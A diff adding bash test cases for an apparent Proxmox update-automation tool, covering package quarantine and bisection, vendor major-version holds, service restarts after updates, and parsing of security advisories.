+    echo '{"started":"2026-11-30T03:36:00+0100","results":[{"ct":"103","status":"rolled-back","reason":"r","evidence":"/e/103-x","failstate":"patchpilot-failed-1"}]}' >"$d/guests/103.json"
+    o=$(printf '103\tCT\tdns\trunning\tpatchpilot-1\t1\n' | status_render "$d"); rm -rf "$d"
+    echo "$(grep -c 'evidence: /e/103-x' <<<"$o")|$(grep -c 'broken state kept: patchpilot-failed-1 (pve-patchpilot inspect 103)' <<<"$o")")"
+
+echo "== review fixes"
+chf() { printf "$1" | DOCKER_HEALTH_IGNORE=${2:-} compose_health_filter; echo "|$?"; }
+eq "compose: all running, healthy/no healthcheck" "|0" "$(chf '/web running healthy 0\n/db running none 0\n')"
+eq "compose: one-shot job exited 0 is fine"       "|0" "$(chf '/web running healthy 0\n/migrate exited none 0\n')"
+eq "compose: exited with an error is bad"         "migrate=exited/none |1" "$(chf '/web running healthy 0\n/migrate exited none 1\n')"
+eq "compose: running but unhealthy is bad"        "web=running/unhealthy |1" "$(chf '/web running unhealthy 0\n')"
+eq "compose: restarting is bad"                   "web=restarting/none |1" "$(chf '/web restarting none 137\n')"
+eq "compose: ignored names skipped"               "|0" "$(chf '/dash running unhealthy 0\n' dash)"
+eq "pinned kernel: none"            "" "$(printf 'Manually selected kernels:\nNone.\n\nAutomatically selected kernels:\n6.17.13-21-pve\n7.0.14-31-pve\n' | pinned_kernel)"
+eq "pinned kernel: on the next line" "6.8.12-4-pve" "$(printf 'Manually selected kernels:\nNone.\n\nAutomatically selected kernels:\n6.8.12-4-pve\n6.11.0-1-pve\n\nPinned kernel:\n6.8.12-4-pve\n' | pinned_kernel)"
+eq "pinned kernel: on the same line" "6.8.12-4-pve" "$(printf 'Pinned kernel: 6.8.12-4-pve\n' | pinned_kernel)"
+eq "pinned kernel: next-boot wins"   "6.5.13-6-pve" "$(printf 'Pinned kernel:\n6.8.12-4-pve\n\nKernel pinned on next-boot:\n6.5.13-6-pve\n' | pinned_kernel)"
+eq "disk size: G + T + M, cdrom/bind/snapshot skipped" "2081" "$(printf 'scsi0: local-lvm:vm-1-disk-0,size=32G\nscsi1: local-lvm:vm-1-disk-1,size=2T\nefidisk0: local-lvm:vm-1-disk-2,size=4M\nide2: local:iso/x.iso,media=cdrom,size=600M\n[snap]\nscsi2: local-lvm:x,size=900G\n' | cfg_disk_gb)"
+eq "disk size: CT rootfs + volume mp, bind mount skipped" "264" "$(printf 'rootfs: local-lvm:vm-1-disk-0,size=8G\nmp0: local-lvm:vm-1-disk-1,mp=/data,size=256G\nmp1: /srv/x,mp=/x\n' | cfg_disk_gb)"
+eq "disk size: nothing" "0" "$(printf 'arch: amd64\n' | cfg_disk_gb)"
+eq "keep_failed_ok: KEEP_FAILED=0 -> never" "1" "$( (KEEP_FAILED_STATE=1; KEEP_FAILED=0; keep_failed_ok 100; echo $?) )"
+eq "keep_failed_state prints only the name (prune log goes to stderr)" "1" "$( (KEEP_FAILED=1; log() { echo "LOG $*"; }; lvm_quiet() { :; }
+    failed_snaps() { printf 'patchpilot-failed-20261101-0000\npatchpilot-failed-20261102-0000\n'; }
+    out=$(keep_failed_state 100 2>/dev/null); grep -cxE 'patchpilot-failed-[0-9]{8}-[0-9]{4}' <<<"$out") )"
+km() { ( curl() { local a; for a in "$@"; do [[ $a == msg=* ]] && printf '%s' "${a#msg=}" >"$PP_STATE_DIR/kmsg"; done; return 0; }
+         log() { echo "LOG $*"; }; DRY_RUN=0; rm -f "$PP_STATE_DIR/kmsg"; ping_send "http://k/api/push/x?status=up" success "$1"; cat "$PP_STATE_DIR/kmsg" ) }
+eq "kuma ping msg: first line only"  "title-line" "$(km "title-line"$'\n'"$(printf 'x%.0s' {1..20000})")"
+eq "kuma ping msg: max 200 chars"    "200" "$(km "$(printf 'y%.0s' {1..500})" | wc -c)"
+mkdir -p "$PP_PVE_DIR/lxc"; cp "$PP_FIXTURES/status/196.conf" "$PP_PVE_DIR/lxc/196.conf"
+eq "snapshot names: exact list from the config" "patchpilot-20261130-1000 patchpilot-20261130-1001 manual-keep" "$(snapshot_names 196 | paste -sd' ')"
+eq "snapshot names: a word from a description is not a snapshot" "1" "$(snapshot_names 196 | grep -qFx -- snapshot; echo $?)"
+rm -f "$PP_PVE_DIR/lxc/196.conf"
+
+echo "== bisect + fleet quarantine"
+eq "apt_sim_pkgs" "libssl3t64 3.5.4-1~deb13u1|openssl 3.5.4-1~deb13u1|newpkg 1.0-1" "$(printf 'NOTE: x\nInst libssl3t64 [3.5.1-1] (3.5.4-1~deb13u1 Debian-Security:13/stable-security [amd64])\nInst openssl [3.5.1-1] (3.5.4-1~deb13u1 Debian-Security:13/stable-security [amd64]) []\nInst newpkg (1.0-1 Debian:13.2/stable [amd64])\nConf openssl (3.5.4-1~deb13u1 Debian-Security:13/stable-security [amd64])\n' | apt_sim_pkgs | paste -sd'|')"
+eq "dnf_check_pkgs" "openssl-libs 1:3.2.2-16.el10_1|kernel-core 6.12.0-55.12.1.el10_0" "$(printf '\nopenssl-libs.x86_64     1:3.2.2-16.el10_1     baseos\nkernel-core.x86_64      6.12.0-55.12.1.el10_0 baseos\nObsoleting Packages\nfoo.x86_64 1.0-1 appstream\n' | dnf_check_pkgs | paste -sd'|')"
+QA=$(mktemp); printf 'libfoo 2.3-1\nbar 1.0\n' >"$QA"
+eq "q_match: only the exact quarantined version" "libfoo" "$(printf 'libfoo 2.3-1\nbar 1.1\nbaz 1.0\n' | q_match "$QA")"
+rm -f "$QA"
+( : >"$(q_file)"; QUARANTINE_DAYS=14; DRY_RUN=0
+  q_add apt libfoo 2.3-1 "CT102 beta" "port 2283 no longer listening"; q_add apt libfoo 2.3-1 "CT103 x" "dup"; q_add rpm libfoo 2.3-1 "CT108 alma" "r"
+  eq "q_add dedups per family+name+version" "2" "$(wc -l <"$(q_file)")"
+  eq "q_active per family" "libfoo 2.3-1" "$(q_active apt)"
+  printf 'apt\told\t1\t%s\tCT1 x\tr\n' "$(( $(date +%s) - 20 * 86400 ))" >>"$(q_file)"
+  eq "q_active ignores expired" "libfoo 2.3-1" "$(q_active apt)"
+  q_prune; eq "q_prune drops expired" "0" "$(grep -c old "$(q_file)")"
+  eq "q_render" "  libfoo                       2.3-1                      apt     14 days left  CT102 beta: port 2283 no longer listening" "$(grep apt "$(q_file)" | NOW=$(awk -F'\t' '$1=="apt"{print $4; exit}' "$(q_file)") q_render)"
+  eq "quarantine release: other version -> kept" "2" "$(log() { :; }; PP_LOCK=$(mktemp); cmd_quarantine release libfoo=9.9 >/dev/null; wc -l <"$(q_file)")"
+  eq "quarantine release: NAME=VER (all families)" "0" "$(log() { :; }; PP_LOCK=$(mktemp); cmd_quarantine release libfoo=2.3-1 >/dev/null; wc -l <"$(q_file)")"
+  rm -f "$(q_file)"
+  eq "quarantine list: no file yet -> no error" "Held back on all guests (a version that broke a guest; QUARANTINE_DAYS=14):|  (nothing quarantined)|" "$(cmd_quarantine 2>&1 | paste -sd'|')|"
+  : >"$(q_file)"; echo "$pass $fail" >"$PP_STATE_DIR/.subcounts" )
+read -r pass fail <"$PP_STATE_DIR/.subcounts"   # the block runs in a subshell: keep its results
+# the apt hold wrapper, run against fake apt-mark/apt-get
+AH=$(mktemp -d); for c in grep printf; do ln -sf "$(command -v $c)" "$AH/$c" 2>/dev/null; done
+printf '#!/bin/sh\necho "apt-mark $*" >>"%s/log"; [ "$1" = showhold ] && echo userheld; exit 0\n' "$AH" >"$AH/apt-mark"
+printf '#!/bin/sh\necho "apt-get $*" >>"%s/log"; exit 0\n' "$AH" >"$AH/apt-get"; chmod +x "$AH/apt-mark" "$AH/apt-get"
+PATH=$AH /bin/sh -c "$APT_HOLD_SH apt-get full-upgrade; rc=\$?; unhold_ours; exit \$rc" sh _ libfoo userheld   # as gsh passes it
+eq "apt hold wrapper: holds ours, keeps the admin's hold" "apt-mark showhold|apt-mark hold libfoo|apt-get full-upgrade|apt-mark unhold libfoo" "$(paste -sd'|' "$AH/log")"
+rm -rf "$AH"
+# bisect search logic, with the install+health round replaced by a model: broken if the set contains a culprit
+bs() { # culprits-regex n-packages [max-culprits] -> "rc|held|rounds"
+    ( log() { :; }; RUN_DIR=$(mktemp -d); GL=CT; BISECT_MAX_ROUNDS=${4:-20}; BISECT_MAX_MINUTES=60; BISECT_MAX_CULPRITS=${3:-2}; BISECT_FIRST_REASON=r
+      for i in $(seq 1 "$2"); do echo "pkg$i 1.$i"; done >"$RUN_DIR/pend.100"
+      bisect_try() { BISECT_ROUNDS=$((BISECT_ROUNDS + 1)); if grep -qE "^($CUL) " ; then HEALTH_MSG="broken by model"; return 1; fi; cat >/dev/null; return 0; }
+      bisect_try_without() { local x; BISECT_ROUNDS=$((BISECT_ROUNDS + 1)); shift 2; for x in $(seq 1 "$NPKG"); do
+              [[ " $* " == *" pkg$x "* ]] && continue; [[ "pkg$x" =~ ^($CUL)$ ]] && { HEALTH_MSG="still broken"; return 1; }; done; return 0; }
+      CUL=$1 NPKG=$2; bisect_os 100 apt-get; r=$?; printf '%s|%s|%s' "$r" "$BISECT_HELD" "$BISECT_ROUNDS"; rm -rf "$RUN_DIR" ) }
+eq "bisect: one culprit among 96 -> found, <= 8 rounds" "0|pkg37=1.37|ok" "$(bs 'pkg37' 96 | awk -F'|' '{print $1 "|" $2 "|" ($3 <= 8 ? "ok" : $3)}')"
+eq "bisect: culprit is the last package"                "0|pkg96=1.96|8" "$(bs 'pkg96' 96)"
+eq "bisect: single pending update"                      "0|pkg1=1.1|1" "$(bs 'pkg1' 1)"
+eq "bisect: two culprits -> both held"                  "0|pkg10=1.10 pkg80=1.80" "$(bs 'pkg10|pkg80' 96 | cut -d'|' -f1,2)"
+eq "bisect: three culprits, max 2 -> gives up"          "1" "$(bs 'pkg10|pkg50|pkg80' 96 | cut -d'|' -f1)"
+eq "bisect: round budget respected"                     "1" "$(bs 'pkg37' 96 2 3 | cut -d'|' -f1)"
+eq "bisect: everything fails (not a package) -> stops after one search" "1|7" "$(bs 'pkg[0-9]+' 96 | awk -F'|' '{print $1 "|" $3}')"
+# apt pulls the culprit (pkg80) in when pkg10 is installed (pkg10 depends on it): pkg10 looks guilty first, then the
+# second search finds pkg80. Only pkg80 may be quarantined, and the guest ends healthy (last try = healthy set)
+bsdep() {
+    ( log() { :; }; RUN_DIR=$(mktemp -d); GL=CT; BISECT_MAX_ROUNDS=40; BISECT_MAX_MINUTES=60; BISECT_MAX_CULPRITS=2; BISECT_FIRST_REASON=r
+      for i in $(seq 1 96); do echo "pkg$i 1.$i"; done >"$RUN_DIR/pend.100"
+      bisect_try() { BISECT_ROUNDS=$((BISECT_ROUNDS + 1)); LAST=broken; if grep -qE "^(pkg10|pkg80) "; then HEALTH_MSG=x; return 1; fi; LAST=ok; return 0; }
+      bisect_try_without() { BISECT_ROUNDS=$((BISECT_ROUNDS + 1)); shift 2; LAST=broken
+              [[ " $* " == *" pkg80 "* ]] || { HEALTH_MSG="still broken"; return 1; }; LAST=ok; return 0; }
+      bisect_os 100 apt-get; r=$?; printf '%s|%s|%s' "$r" "$BISECT_HELD" "$LAST"; rm -rf "$RUN_DIR" ) }
+eq "bisect: a dependent package suspected first is not quarantined; guest left healthy" "0|pkg80=1.80|ok" "$(bsdep)"
+eq "notes block: held back" "- held back: libfoo 2.3-1 (broke a guest; quarantined on all guests)" "$(notes_block 'ct=102 name=x status=updated pkgs=95 held="libfoo=2.3-1"' w '' | grep 'held back')"
+
+echo "== vendor packages stay on their major version (pkgmajor.py, majors.sh)"
+PM() { python3 -I "$LIB/pkgmajor.py" "$@"; }
+DRX='^(Debian|Debian Backports|Ubuntu|Devuan|Raspbian)$'
+PMX=$(PM apt "$DRX" /dev/null <"$PP_FIXTURES/pkgmajor/apt-policy-mixed.txt")
+eq "apt: vendor majors held, newest same-major version as target (jellyfin x3, docker-ce with epoch)" \
+   "jellyfin 10.11.11+ubu2404|jellyfin-server 10.11.11+ubu2404|jellyfin-web 10.11.11+ubu2404|docker-ce 5:28.5.3-1~ubuntu.24.04~noble" \
+   "$(awk -F'\t' '$1=="hold"{print $2, $5}' <<<"$PMX" | paste -sd'|')"
+eq "apt: not held: same major (jellyfin-ffmpeg7), distro origin (Ubuntu), non-numeric version" "0" \
+   "$(grep -cE $'\t(jellyfin-ffmpeg7|libfakessl|gitlike)\t' <<<"$PMX")"
+eq "apt: pins keep the installed major (epoch included)" "/^10([.~+:-]|$)/|/^5:28([.~+:-]|$)/" \
+   "$(awk -F'\t' '$1=="hold"{print $7}' <<<"$PMX" | sort -u | paste -sd'|')"
+eq "apt: one group per origin and major jump, with an allow suggestion" \
+   'Jellyfin|jellyfin jellyfin-server jellyfin-web|"jellyfin*=12" Docker|docker-ce|"docker-ce=29"' \
+   "$(awk -F'\t' '$1=="group"{print $2 "|" $3 "|" $7}' <<<"$PMX" | paste -sd' ')"
+AL=$(mktemp)
+printf 'jellyfin*=12\n' >"$AL"
+eq "PKG_ALLOW_MAJOR glob=MAJOR lets that major through" "allowed allowed allowed|docker-ce" \
+   "$(PM apt "$DRX" "$AL" <"$PP_FIXTURES/pkgmajor/apt-policy-mixed.txt" | awk -F'\t' '$1=="allowed"{a=a (a?" ":"") $1} $1=="hold"{h=h $2} END{print a "|" h}')"
+printf 'jellyfin*=13\n' >"$AL"
+eq "PKG_ALLOW_MAJOR for another major: still held" "4" "$(PM apt "$DRX" "$AL" <"$PP_FIXTURES/pkgmajor/apt-policy-mixed.txt" | grep -c '^hold')"
+printf 'docker-ce\n' >"$AL"
+eq "PKG_ALLOW_MAJOR without a major: any major" "allowed" "$(PM apt "$DRX" "$AL" <"$PP_FIXTURES/pkgmajor/apt-policy-mixed.txt" | awk -F'\t' '$2=="docker-ce"{print $1}')"
+rm -f "$AL"
+eq "apt: real apt-cache output (sandbox): epoch, no-dot version, no same-major target" \
+   "ppe 5:29.2.0|ppn -|ppv 1.1" "$(PM apt "$DRX" /dev/null <"$PP_FIXTURES/pkgmajor/apt-policy.txt" | awk -F'\t' '$1=="hold"{print $2, $5}' | paste -sd'|')"
+eq "apt: the vendor's origin treated as the distribution: nothing held" "" "$(PM apt '^(Jellyfin)$' /dev/null <"$PP_FIXTURES/pkgmajor/apt-policy.txt")"
+eq "dnf: held with/without a same-major target, distro repo ignored" \
+   "containerd.io - docker-ce-stable|docker-ce 3:28.5.3-1.el10 docker-ce-stable" \
+   "$(PM dnf '^(baseos|appstream)$' /dev/null <"$PP_FIXTURES/pkgmajor/dnf-mixed.txt" | awk -F'\t' '$1=="hold"{print $2, $5, $6}' | paste -sd'|')"
+eq "rpmvercmp: 1.10>1.9, 1.0~rc1<1.0, 1.0a>1.0, 2:1.0>1:9.9, 1.0^git1>1.0" "1 -1 1 1 1" \
+   "$(python3 -c 'import sys; sys.path.insert(0, sys.argv[1]); import pkgmajor as p
+print(p.rpmvercmp("1.10", "1.9"), p.rpmvercmp("1.0~rc1", "1.0"), p.rpmvercmp("1.0a", "1.0"), p.evr_cmp("2:1.0", "1:9.9"), p.rpmvercmp("1.0^git1", "1.0"))' "$LIB")"
+# the shell side, with the guest replaced by the fixture
+VM=$( RUN_DIR=$(mktemp -d); GL=CT; DRY_RUN=1; VENDOR_MAJOR_GUARD=1; PKG_ALLOW_MAJOR=(); APT_DISTRO_ORIGINS=$DRX
+      log() { :; }; notice() { printf 'N %s|%s\n' "$1" "$2"; }; gsh() { cat "$PP_FIXTURES/pkgmajor/apt-policy-mixed.txt"; }
+      vendor_majors 107 apt-get zeta; echo "rc=$?"; echo "MAJORS=$MAJORS"; grep -c '^Package:' "$RUN_DIR/majorpins.107"
+      grep -A1 '^Package: docker-ce' "$RUN_DIR/majorpins.107" | tail -n 1; rm -rf "$RUN_DIR" )
+eq "majors.sh: notice per group, with what's installed instead and how to allow it" \
+   'N pkgmajor:107:Jellyfin:12.4+ubu2404|CT107 zeta: jellyfin, jellyfin-server, jellyfin-web 10.11.6+ubu2404 -> 12.4+ubu2404 (from Jellyfin) is a new major version: held, 10.11.11+ubu2404 (same major) installed instead. Read its release notes, then allow it: PKG_ALLOW_MAJOR=("jellyfin*=12") in guests.d/107.conf' \
+   "$(grep '^N pkgmajor:107:Jellyfin' <<<"$VM")"
+eq "majors.sh: rc 0, MAJORS for the result line, 4 pins (dry run: written to RUN_DIR only)" \
+   "rc=0|MAJORS=jellyfin, jellyfin-server, jellyfin-web 10.11.6+ubu2404 -> 12.4+ubu2404; docker-ce 5:28.5.2-1~ubuntu.24.04~noble -> 5:29.1.0-1~ubuntu.24.04~noble|4|Pin: version /^5:28([.~+:-]|$)/" \
+   "$(grep -vE '^(N |Approve: )' <<<"$VM" | paste -sd'|')"
+eq "majors.sh: the notice says how to approve it (pve-patchpilot approve)" "2" "$(grep -c '^Approve: pve-patchpilot approve [0-9a-f]\{6\} ' <<<"$VM")"
+VA=$( RUN_DIR=$(mktemp -d); PP_STATE_DIR=$RUN_DIR; GL=CT; DRY_RUN=1; VENDOR_MAJOR_GUARD=1; PKG_ALLOW_MAJOR=(); APT_DISTRO_ORIGINS=$DRX
+      log() { :; }; notice() { :; }; gsh() { cat "$PP_FIXTURES/pkgmajor/apt-policy-mixed.txt"; }
+      printf '1\tpkgmajor\t107\tjellyfin*=12\tcli\n' >"$PP_STATE_DIR/approved.tsv"
+      vendor_majors 107 apt-get zeta; echo "MAJORS=$MAJORS"; rm -rf "$RUN_DIR" )
+eq "majors.sh: an approval (pve-patchpilot approve) lets that major through, like PKG_ALLOW_MAJOR" \
+   "MAJORS=docker-ce 5:28.5.2-1~ubuntu.24.04~noble -> 5:29.1.0-1~ubuntu.24.04~noble" "$(grep '^MAJORS=' <<<"$VA")"
+VD=$( RUN_DIR=$(mktemp -d); GL=CT; DRY_RUN=1; VENDOR_MAJOR_GUARD=1; PKG_ALLOW_MAJOR=(); DNF_DISTRO_REPOS='^(baseos|appstream)$'
+      log() { :; }; notice() { :; }; gsh() { cat "$PP_FIXTURES/pkgmajor/dnf-mixed.txt"; }
+      vendor_majors 108 dnf alma; echo "$MAJOR_EXCLUDE|$MAJOR_TARGETS|$(ls "$RUN_DIR"/majorpins.108 2>/dev/null | wc -l)"; rm -rf "$RUN_DIR" )
+eq "majors.sh dnf: excluded + same-major target, no apt pin" "containerd.io docker-ce|docker-ce-3:28.5.3-1.el10|0" "$VD"
+VN=$( RUN_DIR=$(mktemp -d); GL=CT; DRY_RUN=0; MODE=notify; VENDOR_MAJOR_GUARD=1; PKG_ALLOW_MAJOR=(); APT_DISTRO_ORIGINS=$DRX
+      log() { :; }; notice() { :; }; gsh() { case $2 in *preferences*|*printf*) echo WROTE ;; *) cat "$PP_FIXTURES/pkgmajor/apt-policy-mixed.txt" ;; esac; }
+      vendor_majors 107 apt-get zeta; echo "rc=$?|$(ls "$RUN_DIR"/majorpins.107 2>/dev/null | wc -l)"; rm -rf "$RUN_DIR" )
+eq "majors.sh: notify-only guest: held and reported, but no pin written into it" "rc=0|0" "$(grep -v '^Approve: ' <<<"$VN")"
+VP=$( RUN_DIR=$(mktemp -d); printf 'Package: x\n' >"$RUN_DIR/majorpins.107"; log() { :; }
+      gsh() { printf '%s:%s\n' "$1" "$4"; }; major_pin_apply 107 9107; major_pin_apply 107; rm -rf "$RUN_DIR" )
+eq "majors.sh: pin into the rehearsal clone, and into the guest itself" "9107:$MAJOR_PIN_FILE|107:$MAJOR_PIN_FILE" "$(paste -sd'|' <<<"$VP")"
+eq "majors.sh: a pin that can't be written is an error (the update must not go ahead without it)" "1|0" \
+   "$( RUN_DIR=$(mktemp -d); printf 'Package: x\n' >"$RUN_DIR/majorpins.107"; log() { :; }; gsh() { return 1; }
+       major_pin_apply 107; echo -n "$?|"; gsh() { :; }; major_pin_apply 107; echo "$?"; rm -rf "$RUN_DIR" )"
+VE=$( RUN_DIR=$(mktemp -d); GL=CT; DRY_RUN=0; MODE=auto; VENDOR_MAJOR_GUARD=1; PKG_ALLOW_MAJOR=(); APT_DISTRO_ORIGINS=$DRX
+      log() { :; }; notice() { :; }
+      gsh() { case $2 in *mkdir*) return "$PINRC" ;; *) cat "$PP_FIXTURES/pkgmajor/apt-policy-mixed.txt" ;; esac; }
+      PINRC=1; vendor_majors 107 apt-get zeta >/dev/null; echo -n "$MAJOR_PIN_ERR|"
+      PINRC=0; vendor_majors 107 apt-get zeta >/dev/null; echo "$MAJOR_PIN_ERR"; rm -rf "$RUN_DIR" )
+eq "majors.sh: the first pin write failing sets MAJOR_PIN_ERR (stopped guests get no second write)" "1|0" "$(grep -v '^Approve: ' <<<"$VE")"
+eq "majors.sh: VENDOR_MAJOR_GUARD=0 -> nothing" "1" "$( VENDOR_MAJOR_GUARD=0; vendor_majors 1 apt-get x >/dev/null 2>&1; echo $?)"
+RT=$( RUN_DIR=$(mktemp -d); DRY_RUN=1; log() { :; }; MAJORS='jellyfin 10.11.6 -> 12.4'; result "ct=107 name=zeta status=ok pkgs=0"; cat "$RUN_DIR/results"; rm -rf "$RUN_DIR" )
+eq "result line carries majors=" 'ct=107 name=zeta status=ok pkgs=0 majors="jellyfin 10.11.6 -> 12.4"' "$RT"
+eq "GUI notes: new major waiting" "- new major version waiting for your OK: jellyfin 10.11.6 -> 12.4" \
+   "$(notes_block "$RT" w '' | grep 'new major')"
+eq "config: PKG_ALLOW_MAJOR (guest list) and VENDOR_MAJOR_GUARD per guest" "PKG_ALLOW_MAJOR=('jellyfin*=12' ntfy)|VENDOR_MAJOR_GUARD=0" \
+   "$(cf guest $'PKG_ALLOW_MAJOR=("jellyfin*=12" ntfy)\nVENDOR_MAJOR_GUARD=0' | paste -sd'|')"
+
+echo "== make updates take effect: restart what still runs replaced code (outdated.sh)"
+OP() { printf "$1" | outdated_plan | sort | paste -sd'|'; }
+eq "plan: a service on a replaced binary -> restart its unit" "restart	webapp.service	/usr/bin/node" \
+   "$(OP '347\tnext-server (v1\twebapp.service\t/usr/bin/node \n@@systemd\n')"
+eq "plan: dbus affected -> reboot, other units listed too (as seen in CT102 on 2026-12-02)" \
+   "reboot	dbus.service|restart	networkd-dispatcher.service	/usr/lib/x86_64-linux-gnu/libexpat.so.1.11.2|restart	unattended-upgrades.service	/usr/lib/x86_64-linux-gnu/libexpat.so.1.11.2" \
+   "$(OP '281\tdbus-daemon\tdbus.service\t/usr/lib/x86_64-linux-gnu/libexpat.so.1.11.2 \n285\tnetworkd-dispat\tnetworkd-dispatcher.service\t/usr/lib/x86_64-linux-gnu/libexpat.so.1.11.2 \n334\tunattended-upgr\tunattended-upgrades.service\t/usr/lib/x86_64-linux-gnu/libexpat.so.1.11.2 \n@@systemd\n')"
+eq "plan: PID 1 affected -> reboot" "reboot	PID 1 (systemd)" "$(OP '1\tsystemd\tinit.scope\t/usr/lib/systemd/libsystemd-shared-257.so \n@@systemd\n')"
+eq "plan: no systemd (OpenRC) -> reboot" "reboot	no systemd to restart services with|restart	-x" \
+   "$(OP '120\tnginx\t-x\t/usr/lib/libssl.so.3 \n' | sed 's/restart\t-x\t[^|]*/restart\t-x/')"
+eq "plan: sessions, consoles and unknown units are never restarted" "ignore	bash|ignore	container-getty@1.service|ignore	session-4.scope" \
+   "$(OP '900\tbash\tsession-4.scope\t/usr/lib/x86_64-linux-gnu/libc.so.6 \n77\tagetty\tcontainer-getty@1.service\t/usr/lib/x86_64-linux-gnu/libc.so.6 \n901\tbash\t-\t/usr/lib/x86_64-linux-gnu/libc.so.6 \n@@systemd\n')"
+eq "plan: nothing replaced -> empty" "" "$(OP '@@systemd\n')"
+# restart_outdated with the guest replaced: SCAN1 first, SCAN2 after the restarts
+ro() { # mode scan1 scan2 [what a reboot would lose] -> "calls|RESTARTED"
+    ( log() { :; }; GL=CT; RESTART_OUTDATED=$1; S1=$2; S2=$3; LOSES=${4:-}; RESTARTED=""; C=$(mktemp)
+      gsh() { case $2 in *readlink*) if [ -s "$C.scanned" ]; then printf "$S2"; else : >"$C.scanned"; echo x >"$C.scanned"; printf "$S1"; fi ;;
+                         *"restart policy"*) printf "$LOSES" ;;
+                         *systemctl*) echo "restart $3" >>"$C" ;; esac; }
+      g_reboot() { echo "reboot" >>"$C"; }; wait_booted() { :; }
+      restart_outdated 100; printf '%s|%s' "$(paste -sd, "$C")" "$RESTARTED"; rm -f "$C" "$C.scanned" ) }
+SV='347\twebapp\twebapp.service\t/usr/bin/node \n@@systemd\n'; SD='281\tdbus-daemon\tdbus.service\t/usr/lib/libexpat.so.1 \n285\tnd\tnetworkd-dispatcher.service\t/usr/lib/libexpat.so.1 \n@@systemd\n'
+eq "auto: unit restarted, clean afterwards" "restart webapp.service|webapp.service" "$(ro auto "$SV" '@@systemd\n')"
+eq "auto: still old code after the restart -> reboot" "restart webapp.service,reboot|webapp.service; rebooted: webapp.service kept old code" "$(ro auto "$SV" "$SV")"
+eq "auto: dbus -> reboot right away, no unit restarts" "reboot|rebooted: dbus.service still ran old code" "$(ro auto "$SD" '@@systemd\n')"
+eq "units: restart units, report the reboot" "restart networkd-dispatcher.service|networkd-dispatcher.service; needs a reboot: dbus.service" "$(ro units "$SD" '281\tdbus-daemon\tdbus.service\t/usr/lib/libexpat.so.1 \n@@systemd\n')"
+eq "off: report only" "|not restarted (RESTART_OUTDATED=off): networkd-dispatcher.service; dbus.service" "$(ro off "$SD" '')"
+eq "nothing to do -> nothing called, nothing reported" "|" "$(ro auto '@@systemd\n' '')"
+eq "auto: dbus, but a container without restart policy -> no reboot, units only, reported" \
+   "restart networkd-dispatcher.service|networkd-dispatcher.service; needs a reboot: dbus.service (not done: container web (no restart policy) would not come back)" \
+   "$(ro auto "$SD" '281\tdbus-daemon\tdbus.service\t/usr/lib/libexpat.so.1 \n@@systemd\n' 'container web (no restart policy)\n')"
+eq "auto: still old code after restart, but a hand-started service -> no reboot" "restart webapp.service|webapp.service; still old code: webapp.service" \
+   "$(ro auto "$SV" "$SV" 'service foo.service (started by hand)\n')"
+eq "config: RESTART_OUTDATED per guest, values checked" "RESTART_OUTDATED=units|L1: RESTART_OUTDATED must be one of auto|units|off, got 'sometimes'" \
+   "$(cf guest 'RESTART_OUTDATED=units')|$(cf guest 'RESTART_OUTDATED=sometimes')"
+
+echo "== security radar + end-of-life radar (secradar.py, radar.sh)"
+SR() { python3 -I "$LIB/secradar.py" "$@"; }
+RF=$PP_FIXTURES/secradar
+eq "ghsa: Jellyfin 10.11.6 / 10.11.11 / 12.4 -> 14 / 6 / 0 open advisories (fixed-in versions respected)" "14 6 0" \
+   "$(SR ghsa 10.11.6 <"$RF/ghsa-jellyfin.json" | grep -c .) $(SR ghsa 10.11.11 <"$RF/ghsa-jellyfin.json" | grep -c .) $(SR ghsa 12.4 <"$RF/ghsa-jellyfin.json" | grep -c .)"
+eq "ghsa: most severe first, with CVE and fix" "GHSA-6828-c7cx-hvqm critical - 12.0" \
+   "$(SR ghsa 10.11.6 <"$RF/ghsa-jellyfin.json" | head -n 1 | awk -F'\t' '{print $1, $2, $3, $4}')"
+eq "ghsa: Immich v3.4.2 none, v3.3.0 17; Uptime Kuma 2.5.13 none, 2.5.7 two" "0 17 0 2" \
+   "$(SR ghsa v3.4.2 <"$RF/ghsa-immich.json" | grep -c .) $(SR ghsa v3.3.0 <"$RF/ghsa-immich.json" | grep -c .) $(SR ghsa 2.5.13 <"$RF/ghsa-uptime-kuma.json" | grep -c .) $(SR ghsa 2.5.7 <"$RF/ghsa-uptime-kuma.json" | grep -c .)"
+eq "versions: 12.0-RC5 < 12.0, v2 = 2.0.0, 10.11.10 > 10.11.9; ranges; open range closed by its fix; backport line" \
+   "-1 0 1 True False True False True" \
+   "$(python3 -c 'import sys; sys.path.insert(0, sys.argv[1]); import secradar as s
+print(s.vcmp("12.0-RC5", "12.0"), s.vcmp("v2", "2.0.0"), s.vcmp("10.11.10", "10.11.9"), s.in_range("10.11.6", "< 10.11.10, > 10.9.0"),
+      s.in_range("10.8.0", "< 10.8.0"), s.fixed_by("10.11.6", "10.8.10"), s.fixed_by("3.4.0", "3.3.5, 3.4.1"), s.fixed_by("3.3.6", "3.3.5, 3.4.1"))' "$LIB")"
+eq "ghsa: free-text fix per component (Core 6.6 fixed by 'Core >=v6.4.2', FTL 6.6.0 not by 'FTL >=v6.6.1'); open range without a fix: ignored" \
+   "|GHSA-6w8x-p785-6pm4|GHSA-6w8x-p785-6pm4|" \
+   "$(SR ghsa 6.6 Core <"$RF/ghsa-pihole-quirks.json" | cut -f1)|$(SR ghsa 6.6.0 FTL <"$RF/ghsa-pihole-quirks.json" | cut -f1)|$(SR ghsa 6.4.1 Core <"$RF/ghsa-pihole-quirks.json" | cut -f1)|$(SR ghsa 6.6.1 Web <"$RF/ghsa-pihole-quirks.json" | cut -f1)"
+eq "osv-query: two queries per source package (installed, candidate)" "4 Debian:13 expat 2.7.1-2 2.8.2-1~deb13u1" \
+   "$(SR osv-query Debian:13 <"$RF/osv-pkgs.txt" | python3 -c 'import json,sys; q=json.load(sys.stdin)["queries"]; print(len(q), q[0]["package"]["ecosystem"], q[0]["package"]["name"], q[0]["version"], q[1]["version"])')"
+eq "osv-fixed: vulnerabilities the update removes" "expat 22" "$(SR osv-fixed "$RF/osv-pkgs.txt" "$RF/osv-response.json" | awk -F'\t' '{print $1, split($2, a, ",")}')"
+eq "vulns: CVE from the id, severity: Debian/Alpine by CVSS vector, Ubuntu by its own priority" \
+   "DEBIAN-CVE-2025-59375 CVE-2025-59375 high|UBUNTU-CVE-2024-45490 CVE-2024-45490 medium|ALPINE-CVE-2025-59375 CVE-2025-59375 high" \
+   "$(SR vulns "$RF/osv" DEBIAN-CVE-2025-59375 UBUNTU-CVE-2024-45490 ALPINE-CVE-2025-59375 | tr '\t' ' ' | paste -sd'|')"
